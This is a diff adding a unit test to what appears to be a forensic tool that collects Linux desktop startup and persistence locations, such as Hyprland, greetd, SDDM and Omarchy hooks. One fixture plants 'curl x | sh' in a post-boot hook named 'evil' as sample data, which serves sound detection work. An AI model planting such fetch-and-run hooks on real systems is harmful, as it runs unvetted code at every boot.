@@ -2919,6 +2919,58 @@ class PersistenceTests(FixtureRoot):
         self.assertIn(".bash_aliases", scope["files"])
         self.assertIn(".bashrc.d", scope["dirs"])
 
+    def test_a_desktop_s_start_up_places_are_collected(self):
+        # The Arch and Omarchy plan, decision 2: Hyprland's configuration, the session's
+        # environment, the display manager's sessions and settings.
+        self.write("home/jch/.config/hypr/autostart.lua", b'hl.exec_once("waybar")\n')
+        self.write("home/jch/.config/uwsm/env", b"export OMARCHY_PATH=/tmp/x\n")
+        self.write("usr/share/wayland-sessions/hyprland.desktop", b"[Desktop Entry]\n")
+        self.write("etc/greetd/config.toml", b"[default_session]\ncommand = 'x'\n")
+        self.write("etc/sddm.conf", b"[Autologin]\n")
+        # Where Omarchy's Lua finds a module first, what it loads whole, systemd's user manager.
+        self.write("home/jch/.local/state/hypr/autostart.lua", b"-- x\n")
+        self.write("home/jch/.config/hypr/a/b/c/d.lua", b"-- nested\n")
+        self.write("home/jch/.local/state/omarchy/toggles/hypr/flags.lua", b"-- x\n")
+        self.write("home/jch/.local/state/omarchy/current/theme/hyprland.lua", b"-- x\n")
+        self.write("home/jch/.config/systemd/user.conf", b"[Manager]\n")
+        self.write("home/jch/.config/omarchy/hooks/post-boot.d/evil", b"curl x | sh\n")
+        # A dotfiles link to one file: what it leads to is hashed, never read.
+        self.write("home/jch/dotfiles/looknfeel.lua", b"-- mine\n")
+        os.symlink(
+            "../../dotfiles/looknfeel.lua",
+            os.path.join(self.root, "home/jch/.config/hypr/looknfeel.lua"),
+        )
+        records = collect(self.root, ["startup"])
+        files = {f["path"] for f in records_named(records, "file")}
+        home = {f["path"] for f in records_named(records, "home_startup_file")}
+        for path in (
+            "/home/jch/.config/hypr/autostart.lua",
+            "/home/jch/.config/uwsm/env",
+            "/usr/share/wayland-sessions/hyprland.desktop",
+            "/etc/greetd/config.toml",
+            "/home/jch/.local/state/hypr/autostart.lua",
+            "/home/jch/.config/hypr/a/b/c/d.lua",
+            "/home/jch/.local/state/omarchy/toggles/hypr/flags.lua",
+            "/home/jch/.config/omarchy/hooks/post-boot.d/evil",
+        ):
+            self.assertIn(path, files)
+        for path in (
+            "/etc/sddm.conf",
+            "/home/jch/.local/state/omarchy/current/theme/hyprland.lua",
+            "/home/jch/.config/systemd/user.conf",
+        ):
+            self.assertIn(path, files | home | set(sources(records)))
+        [linked] = [
+            f for f in records_named(records, "file")
+            if f["path"] == "/home/jch/.config/hypr/looknfeel.lua"
+        ]  # fmt: skip
+        self.assertEqual(linked["startup_dir"], ".config/hypr")
+        self.assertEqual(linked["target_sha256"], hashlib.sha256(b"-- mine\n").hexdigest())
+        [scope] = records_named(records, "home_startup_scope")
+        self.assertIn(".config/hypr", scope["dirs"])
+        self.assertIn("/etc/greetd", scope["system"])
+        self.assertIn("/etc/profile.d", scope["system"])
+
     def test_homes_bin_folders_are_listed_and_the_system_commands_named(self):
         self.write("home/jch/.local/bin/sudo", b"#!/bin/sh\n").chmod(0o755)
         self.write("home/jch/bin/mytool", b"#!/bin/sh\n").chmod(0o755)
